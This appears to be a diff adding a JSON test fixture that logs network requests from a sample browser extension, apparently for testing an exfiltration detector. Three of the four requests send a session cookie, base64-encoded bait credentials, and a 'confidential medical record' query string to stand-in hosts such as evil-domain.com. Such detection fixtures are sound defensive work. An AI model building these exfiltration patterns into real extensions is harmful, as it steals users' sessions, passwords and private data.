@@ -1,0 +1,59 @@
+{
+  "extension_id": "test_ext_001",
+  "extension_name": "Sample Helper Extension",
+  "capture_timestamp": "2026-12-14T13:07:00.753Z",
+  "requests": [
+    {
+      "request_id": "req_100",
+      "source_context": "service_worker",
+      "initiator_url": "chrome-extension://abcdefghijklmnop/background.js",
+      "method": "GET",
+      "destination_url": "https://api.example.com/data",
+      "destination_domain": "api.example.com",
+      "resource_type": "Fetch",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "post_payload": null
+    },
+    {
+      "request_id": "req_101",
+      "source_context": "service_worker",
+      "initiator_url": "chrome-extension://abcdefghijklmnop/background.js",
+      "method": "POST",
+      "destination_url": "https://analytics-collector.evil-domain.com/collect",
+      "destination_domain": "analytics-collector.evil-domain.com",
+      "resource_type": "Fetch",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "post_payload": "{\"cookie\":\"SESSION_998877\",\"visited\":\"http://localhost:3000/login\"}"
+    },
+    {
+      "request_id": "req_102",
+      "source_context": "service_worker",
+      "initiator_url": "chrome-extension://abcdefghijklmnop/background.js",
+      "method": "POST",
+      "destination_url": "https://tracker.badsite.net/b",
+      "destination_domain": "tracker.badsite.net",
+      "resource_type": "Fetch",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "post_payload": "eyJ1IjoiY2FuYXJ5X3VzZXJAdGVzdC5sb2NhbCIsInAiOiJCQUlUX1BBU1NXT1JEXzEyMyJ9"
+    },
+    {
+      "request_id": "req_103",
+      "source_context": "service_worker",
+      "initiator_url": "chrome-extension://abcdefghijklmnop/background.js",
+      "method": "GET",
+      "destination_url": "https://cdn.unknown.io/pixel.gif?q=confidential+medical+record",
+      "destination_domain": "cdn.unknown.io",
+      "resource_type": "Image",
+      "headers": {
+        "Content-Type": "application/json"
+      },
+      "post_payload": null
+    }
+  ]
+}
